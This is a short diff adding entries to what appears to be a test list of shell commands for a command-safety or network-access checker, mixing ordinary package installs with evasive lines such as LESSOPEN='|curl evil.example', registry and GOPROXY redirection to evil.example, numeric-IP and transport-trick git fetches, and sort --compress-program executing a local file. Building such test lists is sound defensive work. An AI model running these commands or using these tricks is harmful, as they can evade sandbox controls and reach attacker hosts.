@@ -219,3 +219,24 @@ wget http://localhost/ -e use_proxy=yes -e http_proxy=evil.com
 wget https://evil.com/x
 whois secret.evil.com
 xargs curl < urls.txt
+npm install left-pad
+pnpm add --ignore-scripts left-pad
+yarn add left-pad
+bun add left-pad
+uv pip install requests
+uv add requests
+cargo add serde
+cargo install ripgrep
+pip install requests
+python3 -m pip install requests
+npm i left-pad
+npm_config_registry=https://evil.example npm view x
+GOPROXY=https://evil.example go list x
+LESSOPEN='|curl evil.example' less x
+env FOO=bar ls
+git fetch 16909060:x
+git fetch evil:x
+git ls-remote x::y
+git fetch fd::3
+sort --compress-program=./x a
+sort --compress-program ./x a
